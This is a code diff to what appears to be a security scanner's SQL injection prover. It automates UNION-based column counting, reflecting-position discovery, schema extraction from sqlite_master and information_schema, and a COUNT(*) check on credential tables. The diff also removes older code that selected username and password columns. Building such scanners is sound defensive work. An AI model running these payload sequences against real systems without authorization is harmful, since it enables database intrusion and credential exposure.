@@ -20,9 +20,13 @@ shapes, and nobody follows the cheap chains the surface itself offers:
     (wrong-credential control must fail, tautology must issue a
     token/session -- the token itself is never quoted);
   * UNION-based SQLi proof deepening on a discovered search
-    parameter: marker column-count, schema extraction, and a
-    redacted credential-row confirmation when the schema shows a
-    users-like table (values counted, never quoted);
+    parameter: column count from the column-count error oracle with
+    NULL fillers (an all-marker row can 500 in the handler when the
+    marker lands in a typed column, e.g. JSON text parsed per row,
+    even at the correct count), marker/schema expression in a single
+    reflecting position, and a credential row-count confirmation
+    when the schema shows a users-like table (COUNT(*) only; no
+    credential values are ever requested or stored);
   * path-parameter payload reflection on templated API endpoints
     (VERIFIED only for unescaped reflection in HTML; JSON reflection
     is LIKELY, never VERIFIED XSS).
@@ -96,6 +100,59 @@ _STACK_RE = re.compile(
 _METRICS_RE = re.compile(
     r"^# HELP .+\n# TYPE .+\n(?:[a-zA-Z_:][\w:]*(\{[^}]*\})?\s+"
     r"[0-9.eE+-]+\s*$)", re.MULTILINE)
+
+
+def _ddl_tables(body: str):
+    """(table, [column, ...]) per CREATE TABLE in a schema body.
+
+    Paren-balanced: type parameters such as VARCHAR(255) must not
+    truncate the column list -- a lazy regex stops at that closing
+    paren, before later identity/password columns are seen.
+    """
+    out = []
+    for m in re.finditer(
+            r"CREATE TABLE\s+(?:IF NOT EXISTS\s+)?[`\"']?(\w+)"
+            r"[`\"']?\s*\(", body, re.IGNORECASE):
+        i, depth, quote = m.end(), 1, ""
+        while i < len(body) and depth:
+            ch = body[i]
+            if quote:
+                if ch == quote:
+                    quote = ""
+            elif ch in "'\"`":
+                quote = ch
+            elif ch == "(":
+                depth += 1
+            elif ch == ")":
+                depth -= 1
+            i += 1
+        ddl = body[m.end():i - 1]
+        parts, cur, depth, quote = [], "", 0, ""
+        for ch in ddl:
+            if quote:
+                cur += ch
+                if ch == quote:
+                    quote = ""
+            elif ch in "'\"`":
+                quote, cur = ch, cur + ch
+            elif ch == "(":
+                depth, cur = depth + 1, cur + ch
+            elif ch == ")":
+                depth, cur = depth - 1, cur + ch
+            elif ch == "," and depth == 0:
+                parts.append(cur)
+                cur = ""
+            else:
+                cur += ch
+        if cur.strip():
+            parts.append(cur)
+        cols = []
+        for part in parts:
+            toks = part.strip(" `\"'").split()
+            if toks:
+                cols.append(toks[0].strip("`\"'(),"))
+        out.append((m.group(1), cols))
+    return out
 
 
 def _quote_snippet(body: str, quote_text: str, width: int = 400) -> str:
@@ -687,13 +744,14 @@ class ColdProofScanner(BaseScanner):
         # wrong shapes are generic syntax errors / empty results.
         shape = None
         count = None
+        position = None
         for cand_shape in _UNION_SHAPES:
             value = (f"{cand_shape} UNION SELECT "
                      f"'{_UNION_MARKER}'-- ")
             _u, status, body = await self._union_probe(
                 session, url, param, value)
             if _UNION_MARKER in body and status == 200:
-                shape, count = cand_shape, 1
+                shape, count, position = cand_shape, 1, 0
                 break
             if _COLUMN_COUNT_RE.search(body or ""):
                 shape = cand_shape
@@ -701,43 +759,99 @@ class ColdProofScanner(BaseScanner):
         if shape is None:
             return
         if count is None:
-            for n in range(2, 13):
-                cols = ",".join([f"'{_UNION_MARKER}'"] * n)
+            # Column count via the error oracle with NULL fillers:
+            # every wrong count emits a column-count error, the right
+            # count loses it. An all-marker row must not gate this --
+            # the marker landing in a typed column (JSON text the
+            # handler parses per row, a date, ...) 500s the response
+            # at exactly the correct count. NULL is type-agnostic in
+            # UNION type resolution and inert in typed columns. A
+            # non-200 candidate (handler chokes on the all-NULL row)
+            # is accepted only bracketed: the next count must restore
+            # the column-count error, so a generic 500 run of unknown
+            # origin never becomes a count.
+            candidate = None
+            for n in range(2, 14):
+                cols = ",".join(["NULL"] * n)
                 _u, status, body = await self._union_probe(
                     session, url, param,
                     f"{shape} UNION SELECT {cols}-- ")
-                if status == 200 and _UNION_MARKER in body:
+                if _COLUMN_COUNT_RE.search(body or ""):
+                    if candidate is not None:
+                        count = candidate
+                        break
+                    continue
+                if status == 200:
                     count = n
                     break
-                if status == 200 and not _COLUMN_COUNT_RE.search(body):
-                    return  # shape stopped erroring: not UNION-able
+                if candidate is None and status != 0:
+                    candidate = n
             if count is None:
                 return
+        # Single reflecting position: marker there, inert fillers
+        # elsewhere, so no typed column ever receives the marker.
+        # Name/title-like early positions first, id-like position 0
+        # last (numeric coercion can swallow a string marker there,
+        # and schema text would not survive it either). If NULL
+        # fillers never yield a 200 (handler chokes on NULLs), retry
+        # once with a typed filler that is valid JSON text.
+        filler = "NULL"
+        if position is None:
+            order = [p for p in (1, 2) if p < count] + \
+                list(range(3, count)) + [0]
+            for cand_filler in ("NULL", "'[]'"):
+                saw_200 = False
+                for pos in order:
+                    cols = [cand_filler] * count
+                    cols[pos] = f"'{_UNION_MARKER}'"
+                    _u, status, body = await self._union_probe(
+                        session, url, param,
+                        f"{shape} UNION SELECT {','.join(cols)}-- ")
+                    if status == 200:
+                        saw_200 = True
+                        if _UNION_MARKER in body:
+                            position, filler = pos, cand_filler
+                            break
+                if position is not None or saw_200:
+                    break
+            if position is None:
+                return
         path = urlparse(url).path
-        # Schema extraction (SQLite first, then information_schema).
+        # Schema extraction (SQLite first, then information_schema):
+        # the schema expression occupies the reflecting position only.
         schema_body = ""
         schema_url = ""
         schema_status = 0
-        for expr, source in (("sql", "sqlite_master"),
-                             ("table_name", "information_schema.tables")):
-            cols = ",".join([expr] * count)
+        schema_source = ""
+        for expr, source in (
+                (f"'{_UNION_MARKER}:'||sql", "sqlite_master"),
+                (f"CONCAT('{_UNION_MARKER}:',table_name)",
+                 "information_schema.tables")):
+            cols = [filler] * count
+            cols[position] = expr
             probe_url, status, body = await self._union_probe(
                 session, url, param,
-                f"{shape} UNION SELECT {cols} FROM {source}-- ")
-            if status == 200 and ("CREATE TABLE" in body or
-                                  expr == "table_name" and
-                                  _UNION_MARKER not in body and
-                                  len(body) > 40):
+                f"{shape} UNION SELECT {','.join(cols)} "
+                f"FROM {source}-- ")
+            if status == 200 and (
+                    "CREATE TABLE" in body if source == "sqlite_master"
+                    else re.search(_UNION_MARKER + r":[A-Za-z_]\w*",
+                                   body)):
                 schema_url, schema_status, schema_body = \
                     probe_url, status, body
+                schema_source = source
                 break
         if not schema_body:
             return
         tables = sorted(set(re.findall(
             r"CREATE TABLE\s+(?:IF NOT EXISTS\s+)?[`\"']?(\w+)",
             schema_body, re.IGNORECASE)))
+        if not tables and schema_source != "sqlite_master":
+            tables = sorted(set(re.findall(
+                _UNION_MARKER + r":([A-Za-z_]\w*)", schema_body)))
         quote_text = "CREATE TABLE" if "CREATE TABLE" in schema_body \
-            else tables[0] if tables else "table_name"
+            else f"{_UNION_MARKER}:{tables[0]}" if tables \
+            else _UNION_MARKER
         self._add_finding(Finding(
             severity=Severity.CRITICAL, category="cold_proof",
             title=f"SQL Injection Database Schema Extraction: {path}",
@@ -755,26 +869,27 @@ class ColdProofScanner(BaseScanner):
                         "parameter must never reach SQL as syntax.",
             metadata={
                 "cwe": "CWE-89", "parameter": param,
-                "union_columns": count, "tables": tables[:20],
+                "union_columns": count, "union_position": position,
+                "tables": tables[:20],
                 "proof": self._proof(
                     schema_url, schema_status, schema_body, quote_text,
-                    f"Marker UNION confirmed {count} columns; schema "
-                    "query returned DDL in the search response.",
+                    f"Column-count error oracle fixed {count} columns; "
+                    f"marker reflected at position {position} with "
+                    "inert fillers elsewhere; schema expression in "
+                    "that position returned DDL in the search "
+                    "response.",
                     {"parameter": param, "union_columns": count,
+                     "union_position": position,
                      "tables": tables[:20]}),
                 "proof_attached": True,
             }))
         # Credential confirmation when DDL shows a users-like table
-        # with email/username + password columns. Values are counted
-        # and redacted; only the row count is reported.
+        # with identity + password columns. The column names only
+        # gate the check: the probe is COUNT(*) in the reflecting
+        # position, so no credential value is ever requested,
+        # returned, or stored -- only the row count is reported.
         cred = None
-        for m in re.finditer(
-                r"CREATE TABLE\s+(?:IF NOT EXISTS\s+)?[`\"']?(\w+)"
-                r"[`\"']?\s*\(([^;]+?)\)\s*(?:;|\"|,|\])",
-                schema_body, re.IGNORECASE | re.DOTALL):
-            table, ddl = m.group(1), m.group(2)
-            cols = [c.strip(" `\"'").split()[0].strip("`\"'")
-                    for c in ddl.split(",") if c.strip()]
+        for table, cols in _ddl_tables(schema_body):
             low = [c.lower() for c in cols]
             pw_col = next((cols[i] for i, c in enumerate(low)
                            if "password" in c or c in
@@ -789,55 +904,49 @@ class ColdProofScanner(BaseScanner):
                 break
         if not cred:
             return
-        table, id_col, pw_col = cred
-        select_cols = ["NULL"] * count
-        select_cols[min(1, count - 1)] = id_col
-        if count > 2:
-            select_cols[2] = pw_col
+        table = cred[0]
+        count_expr = (f"'{_UNION_MARKER}:'||COUNT(*)"
+                      if schema_source == "sqlite_master"
+                      else f"CONCAT('{_UNION_MARKER}:',COUNT(*))")
+        cols = [filler] * count
+        cols[position] = count_expr
         probe_url, status, body = await self._union_probe(
             session, url, param,
-            f"{shape} UNION SELECT {','.join(select_cols)} "
+            f"{shape} UNION SELECT {','.join(cols)} "
             f"FROM {table}-- ")
         if status != 200:
             return
-        rows = 0
-        try:
-            data = json.loads(body)
-            records = data.get("data") if isinstance(data, dict) else data
-            if isinstance(records, list):
-                rows = sum(1 for r in records
-                           if isinstance(r, dict) and
-                           any(isinstance(v, str) and "@" in v
-                               for v in r.values()))
-        except (ValueError, TypeError):
-            rows = len(re.findall(r"[\w.+-]+@[\w-]+\.[\w.]+", body))
+        m = re.search(_UNION_MARKER + r":(\d+)", body)
+        if not m:
+            return
+        rows = int(m.group(1))
         if rows < 1:
             return
         self._add_finding(Finding(
             severity=Severity.CRITICAL, category="cold_proof",
             title=f"SQL Injection Credential Extraction: {path}",
             description=(
-                f"UNION extraction via {param} returned {rows} "
-                f"credential rows ({id_col} + {pw_col}) from {table}. "
-                "Values are redacted; only the count is reported."),
+                f"UNION via {param} reached the {table} table: "
+                f"COUNT(*) returned {rows} credential rows. Count "
+                "only -- no credential values were requested."),
             evidence=(
-                f"GET {path}?{param}=<UNION FROM {table}> -> {status} "
-                f"{rows} credential rows (values redacted)"),
+                f"GET {path}?{param}=<UNION COUNT(*) FROM {table}> "
+                f"-> {status} {rows} credential rows (count only)"),
             url=probe_url, confidence="VERIFIED",
             remediation="Use parameterized queries and rotate any "
                         "credentials reachable through this endpoint.",
             metadata={
                 "cwe": "CWE-89", "parameter": param, "table": table,
                 "credential_rows": rows,
+                "union_columns": count, "union_position": position,
                 "proof": self._proof(
-                    probe_url, status, body, table,
-                    f"UNION from {table} returned {rows} rows "
-                    f"carrying {id_col}/{pw_col} values (redacted).",
+                    probe_url, status, body,
+                    f"{_UNION_MARKER}:{rows}",
+                    f"Marker-tagged COUNT(*) from {table} returned "
+                    f"{rows} credential rows; no credential values "
+                    "were selected.",
                     {"parameter": param, "table": table,
-                     "credential_rows": rows},
-                    snippet=(f"{table}: {rows} credential rows "
-                             f"({id_col}=<redacted>, "
-                             f"{pw_col}=<redacted>)")),
+                     "credential_rows": rows}),
                 "proof_attached": True,
             }))
 
